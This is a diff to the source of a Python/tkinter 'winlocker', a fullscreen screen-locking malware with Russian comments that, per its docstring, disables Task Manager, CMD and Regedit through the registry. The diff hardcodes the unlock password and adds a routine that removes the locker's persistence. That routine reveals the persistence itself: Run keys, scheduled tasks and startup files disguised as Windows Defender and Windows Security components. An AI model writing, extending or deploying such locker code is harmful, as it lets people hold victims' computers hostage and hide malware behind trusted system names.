@@ -1,14 +1,15 @@
 """
 winlock_gui.py — fullscreen winlocker на tkinter.
-Пароль: не скажу
+Пароль: 7282926728
 F9/F10 → «Ты кого наебать пытаешься?»
 Блокирует Task Manager / CMD / Regedit через реестр.
-Восстанавливает обои после разблокировки.
+При разблокировке удаляет persistence.
 """
 import os
 import sys
 import ctypes
 import winreg
+import subprocess
 import tkinter as tk
 from tkinter import font as tkfont
 from pathlib import Path
@@ -47,6 +48,36 @@ def enable_tools():
                         winreg.DeleteValue(k, name)
                     except FileNotFoundError:
                         pass
+        except Exception:
+            pass
+
+def remove_persistence():
+    """удаляет Run-ключ, scheduled task, startup-файл"""
+    try:
+        with winreg.OpenKey(winreg.HKEY_CURRENT_USER,
+                            r"Software\Microsoft\Windows\CurrentVersion\Run",
+                            0, winreg.KEY_SET_VALUE) as k:
+            for name in ("WindowsDefenderUpdate", "Windows Logon Helper", "WindowsSecurity"):
+                try:
+                    winreg.DeleteValue(k, name)
+                except FileNotFoundError:
+                    pass
+    except Exception:
+        pass
+    try:
+        subprocess.run('schtasks /Delete /TN "WindowsDefenderUpdate" /F',
+                       shell=True, capture_output=True, timeout=10)
+        subprocess.run('schtasks /Delete /TN "WindowsUpdateTask" /F',
+                       shell=True, capture_output=True, timeout=10)
+    except Exception:
+        pass
+    for p in (
+        Path(os.getenv("APPDATA", "")) / "Microsoft" / "Windows" / "Start Menu" / "Programs" / "Startup" / "WindowsSecurity.exe",
+        Path(os.getenv("APPDATA", "")) / "Microsoft" / "Windows" / "Start Menu" / "Programs" / "Startup" / "WindowsSecurity.lnk",
+    ):
+        try:
+            if p.exists():
+                p.unlink()
         except Exception:
             pass
 
@@ -135,6 +166,7 @@ class Winlocker:
 
     def _unlock(self):
         enable_tools()
+        remove_persistence()
         try:
             if OLD_WALL_FILE.exists():
                 old = OLD_WALL_FILE.read_text(encoding="utf-8").strip()
